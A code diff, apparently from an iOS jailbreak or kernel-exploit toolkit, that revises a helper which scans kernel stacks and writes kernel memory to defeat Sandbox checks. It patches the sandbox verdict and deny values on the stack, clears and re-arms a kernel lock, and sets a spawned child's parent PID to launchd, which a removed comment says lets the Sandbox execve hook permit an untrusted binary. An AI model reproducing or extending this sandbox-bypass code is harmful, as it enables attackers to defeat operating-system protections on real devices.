@@ -1827,6 +1827,9 @@ typedef struct {
     volatile uint64_t mapLr;
     volatile uint64_t mapBefore;
     volatile uint64_t mapAfter;
+    volatile uint64_t waitSlotHigh;
+    volatile uint64_t unwindMaxWaitMs;
+    volatile int rearmCount;
 } EPSpawnPatchCtx;
 
 static uint64_t EPSpawnNowMs(void) {
@@ -1949,14 +1952,15 @@ static int EPSpawnScanStack(TCKernel *kernel, EPSpawnPatchCtx *ctx,
     int actions = 0;
     const uint64_t *words = (const uint64_t *)buf;
     size_t nwords = len / 8;
-    int sandboxPatched = 0;
+    int patchedAny = 0;
+    uint64_t highSlot = 0;
     uint64_t bestLoadSlot = 0;
     for (size_t i = 0; i < nwords; ++i) {
         uint64_t vRaw = words[i];
         uint64_t v = EPNormalizePointer(vRaw);
         if (!EPIsKernelPointer(v)) continue;
         uint64_t slot = start + (uint64_t)i * 8;
-        if (!sandboxPatched && EPSpawnIsSandboxVerdictLr(v, ctx->slide) &&
+        if (EPSpawnIsSandboxVerdictLr(v, ctx->slide) &&
             slot + 0x68 <= base + 0x4000) {
             uint64_t res = 0;
             if (EPRead(kernel, slot + 0x20, &res, 8) &&
@@ -1996,8 +2000,8 @@ static int EPSpawnScanStack(TCKernel *kernel, EPSpawnPatchCtx *ctx,
                 ctx->hitDenyAfter = denyAfter;
                 ctx->hitWroteRes = wroteRes ? 1 : 0;
                 ctx->hitWroteDeny = wroteDeny ? 1 : 0;
-                EPSpawnClearLock(kernel, ctx);
-                sandboxPatched = 1;
+                patchedAny = 1;
+                highSlot = slot;
                 actions++;
             }
         }
@@ -2005,6 +2009,10 @@ static int EPSpawnScanStack(TCKernel *kernel, EPSpawnPatchCtx *ctx,
             EPSpawnNoteKernLr(ctx, v);
         if (v == ctx->loadMachLr && slot > bestLoadSlot)
             bestLoadSlot = slot;
+    }
+    if (patchedAny) {
+        ctx->waitSlotHigh = highSlot;
+        (void)EPSpawnClearLock(kernel, ctx);
     }
     if (!ctx->kernLrSlot && bestLoadSlot) {
         ctx->loadSlot = bestLoadSlot;
@@ -2062,17 +2070,14 @@ static void *EPSpawnPatchHelper(void *arg) {
     while (!ctx->go && !ctx->finished) usleep(100);
     uint64_t t0 = EPSpawnNowMs();
     uint64_t prevHead = 0;
-    uint64_t lastVerdictMs = 0;
     int seenVerdict = 0;
-    BOOL needRearm = NO;
     int fastLeft = 0;
+    BOOL waitingUnwind = NO;
+    uint64_t waitStartMs = 0;
     while (!ctx->finished && buf) {
         uint64_t elapsed = EPSpawnNowMs() - t0;
         if (elapsed > 8000) break;
-        /* Find the posix_spawn child as soon as fork1 links it into allproc
-         * (LIST_INSERT_HEAD) and set its p_ppid to 1 so Sandbox's execve
-         * hook sees launchd as the parent and permits an untrusted binary. */
-        if (!ctx->ppidPatched && ctx->allprocAddr) {
+        if (!ctx->ppidPatched && ctx->allprocAddr && !waitingUnwind) {
             uint64_t headRaw = 0;
             if (EPRead(kernel, ctx->allprocAddr, &headRaw, 8)) {
                 uint64_t p = EPNormalizePointer(headRaw);
@@ -2142,20 +2147,33 @@ static void *EPSpawnPatchHelper(void *arg) {
             }
             if (ctx->finished) break;
         }
-        if (needRearm && EPSpawnNowMs() - lastVerdictMs >= 1) {
-            uint32_t lw = [kernel read32OrZero:ctx->lockAddr + 8];
-            uint32_t nw = lw | 0x00410000u;
-            uint64_t z = 0;
-            (void)[kernel writeBuffer:ctx->msgAddr input:&z size:8];
-            (void)[kernel writeBuffer:ctx->lockAddr + 8 input:&nw size:4];
-            needRearm = NO;
+        if (waitingUnwind) {
+            uint64_t ksp = EPSpawnGetKSP(kernel, ctx);
+            uint64_t waited = EPSpawnNowMs() - waitStartMs;
+            if ((ksp && ksp > ctx->waitSlotHigh + 0x10) || waited > 200) {
+                uint32_t lw = [kernel read32OrZero:ctx->lockAddr + 8];
+                uint32_t nw = lw | 0x10000u;
+                uint64_t z = 0;
+                (void)[kernel writeBuffer:ctx->msgAddr input:&z size:8];
+                (void)[kernel writeBuffer:ctx->lockAddr + 8
+                                      input:&nw size:4];
+                ctx->rearmCount++;
+                if (waited > ctx->unwindMaxWaitMs)
+                    ctx->unwindMaxWaitMs = waited;
+                waitingUnwind = NO;
+            }
+            if (waitingUnwind) {
+                if (ctx->finished) break;
+                continue;
+            }
         }
-        int acts = EPSpawnScanStack(kernel, ctx, buf);
-        (void)acts;
+        (void)EPSpawnScanStack(kernel, ctx, buf);
         if (ctx->verdictHit != seenVerdict) {
             seenVerdict = ctx->verdictHit;
-            lastVerdictMs = EPSpawnNowMs();
-            needRearm = YES;
+            waitStartMs = EPSpawnNowMs();
+            waitingUnwind = YES;
+            fastLeft = 0;
+            continue;
         }
         if (ctx->kernLrSlot)
             fastLeft = ctx->mapPatched ? 32 : 64;
@@ -2353,6 +2371,10 @@ BOOL TCExecSpawnChildAttachProbe(NSString **summary, NSError **error) {
         (unsigned long long)(ctx.lastKernLr ? ctx.lastKernLr - ctx.slide : 0),
         ctx.macReturnNonzero, ctx.macReturnPatched,
         ctx.scanCount, ctx.fastPolls, ctx.scanReadFails, lrList]);
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPSPAWN rearm rearmCount=%d unwindMaxWaitMs=%llu waitSlotHigh=0x%llx",
+        ctx.rearmCount, (unsigned long long)ctx.unwindMaxWaitMs,
+        (unsigned long long)ctx.waitSlotHigh]);
 
     BOOL sbAllowsOK = NO, sbAllowsBit = NO;
     uint64_t allows = 0;
